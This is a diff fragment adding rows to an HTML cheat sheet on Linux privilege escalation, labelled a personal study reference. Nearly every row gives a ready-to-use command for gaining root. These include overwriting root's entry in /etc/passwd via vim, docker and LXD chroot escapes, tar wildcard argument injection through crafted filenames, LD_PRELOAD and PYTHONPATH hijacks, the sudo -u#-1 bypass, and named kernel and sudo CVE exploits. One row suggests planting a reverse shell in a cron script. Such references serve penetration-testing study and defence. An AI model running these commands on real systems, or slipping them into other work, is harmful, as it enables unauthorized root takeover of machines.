+<tr><td>GTFOBins cross-check</td><td><code>for i in $(curl -s https://gtfobins.org/api.json | jq -r '.executables|keys[]'); do grep -q "$i" pkgs.list &amp;&amp; echo $i; done</code></td></tr>
+<tr><td>PATH abuse</td><td><code>PATH=.:$PATH; export PATH</code> then drop a malicious same-named binary in cwd</td></tr>
+<tr><td>Wildcard tar abuse</td><td><code>echo "" &gt; --checkpoint=1; echo "" &gt; "--checkpoint-action=exec=sh root.sh"</code></td></tr>
+<tr><td>Capabilities</td><td><code>find / -type f -exec getcap {} \; 2&gt;/dev/null</code></td></tr>
+<tr><td>cap_dac_override -&gt; root</td><td><code>echo -e ':%s/^root:[^:]*:/root::/\nwq!' | vim.basic -es /etc/passwd</code></td></tr>
+<tr><td>LXD group -&gt; root</td><td>Import privileged container, mount <code>source=/ path=/mnt/root</code></td></tr>
+<tr><td>Docker group -&gt; root</td><td><code>docker run -v /:/mnt --rm -it ubuntu chroot /mnt bash</code></td></tr>
+<tr><td>Writable docker.sock</td><td><code>docker -H unix:///var/run/docker.sock run -v /:/mnt --rm -it ubuntu chroot /mnt bash</code></td></tr>
+<tr><td>Kubelet unauth RCE</td><td><code>kubeletctl -i --server IP exec "id" -p POD -c CONTAINER</code></td></tr>
+<tr><td>Cron hijack</td><td><code>pspy64 -pf -i 1000</code> then append a reverse shell to the writable script</td></tr>
+<tr><td>Logrotate (logrotten)</td><td><code>./logrotten -p ./payload /path/to/writable.log</code></td></tr>
+<tr><td>NFS no_root_squash</td><td>Mount remotely as root, drop a SUID shell, run it locally as the target user</td></tr>
+<tr><td>tmux hijack</td><td><code>tmux -S /path/to/shared/socket</code></td></tr>
+<tr><td>Kernel exploit</td><td><code>uname -a</code> -&gt; search "linux &lt;version&gt; exploit" -&gt; compile &amp; run</td></tr>
+<tr><td>LD_PRELOAD (env_keep)</td><td><code>sudo LD_PRELOAD=/tmp/root.so &lt;allowed-binary&gt;</code></td></tr>
+<tr><td>RUNPATH / shared object hijack</td><td><code>readelf -d bin | grep PATH</code> -&gt; drop malicious .so with the missing symbol there</td></tr>
+<tr><td>Python PYTHONPATH hijack</td><td><code>sudo PYTHONPATH=/tmp/ /usr/bin/python3 script.py</code> with a same-named malicious module in /tmp</td></tr>
+<tr><td>Sudo Baron Samedit</td><td><code>CVE-2021-3156</code> -- <code>./sudo-hax-me-a-sandwich &lt;target#&gt;</code></td></tr>
+<tr><td>Sudo UID bypass</td><td><code>sudo -u#-1 &lt;allowed-command&gt;</code> (CVE-2019-14287)</td></tr>
+<tr><td>Pwnkit</td><td><code>CVE-2021-4034</code> -- compile &amp; run poc against pkexec</td></tr>
+<tr><td>Dirty Pipe</td><td><code>CVE-2022-0847</code> -- <code>./exploit-1</code> (passwd) or <code>./exploit-2 &lt;suid-binary&gt;</code></td></tr>
+<tr><td>Netfilter kernel bugs</td><td>CVE-2021-22555 / CVE-2022-25636 / CVE-2023-32233 -- match kernel version, compile, run</td></tr>
+<tr><td>Hardening audit</td><td><code>./lynis audit system</code></td></tr>
+</tbody></table>
+</section><footer>Linux Privilege Escalation &middot; Enumeration to Root &middot; Personal study reference</footer></div></body></html>
